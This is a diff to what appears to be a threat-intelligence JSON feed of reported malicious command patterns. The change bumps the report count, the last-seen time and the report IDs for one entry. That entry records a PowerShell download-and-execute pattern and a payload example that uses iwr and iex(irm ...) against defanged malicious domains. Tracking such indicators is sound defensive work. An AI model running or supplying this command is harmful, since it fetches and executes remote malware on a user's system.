@@ -928,9 +928,9 @@
   {
     "Pattern": "iwr <URL> -UseBasicParsing | Out-Null;iex(irm <URL>);exit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 18,
+    "ReportCount": 19,
     "FirstSeen": "2026-12-12T09:53:37.989000+00:00",
-    "LastSeen": "2026-12-15T13:25:04.530000+00:00",
+    "LastSeen": "2026-12-15T14:08:48.879000+00:00",
     "ReportIds": [
       "cmxk8m35c079g0oml37l900v8",
       "cmxkjtmiv07c70omlzt30433v",
@@ -949,7 +949,8 @@
       "cmxo990w816da0omlsk2u0oun",
       "cmxochju016oq0omljw06p0bl",
       "cmxopg611176c0omlmtn4n92i",
-      "cmxoqhk6h17bd0omlmxkdsflx"
+      "cmxoqhk6h17bd0omlmxkdsflx",
+      "cmxos1t4917g60omln35qvp8m"
     ],
     "PayloadExamples": [
       "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit"
